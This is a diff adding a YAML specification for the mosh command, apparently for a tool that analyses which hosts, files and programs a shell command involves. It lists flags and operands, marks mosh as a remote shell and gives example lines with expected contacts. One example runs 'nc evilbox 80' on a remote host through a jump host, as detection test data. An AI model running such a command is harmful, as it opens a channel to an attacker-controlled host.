@@ -1,0 +1,26 @@
+names: [mosh]
+by: flags
+options:
+  "-4": null
+  "-6": null
+  "-a": null
+  "-n": null
+  "--help": null
+  "--local": null
+  "--no-init": null
+  "--no-ssh-pty": null
+  "--version": null
+  "--ssh": {kind: line, where: here, shell: none}
+operands:
+  - {kind: host, forms: [bare], repeat: false}
+  - {kind: line, where: remote, shell: sh, repeat: true}
+stdin: sent
+classes:
+  - remote-shell
+examples:
+  - line: "mosh -4 --no-init --ssh='ssh -J jump01 -p 2222' svc@gw01 nc evilbox 80"
+    contacts: [evilbox, gw01, jump01]
+  - line: "mosh svc@192.0.2.10"
+    contacts: ["192.0.2.10"]
+    files: {}
+    runs: [mosh]
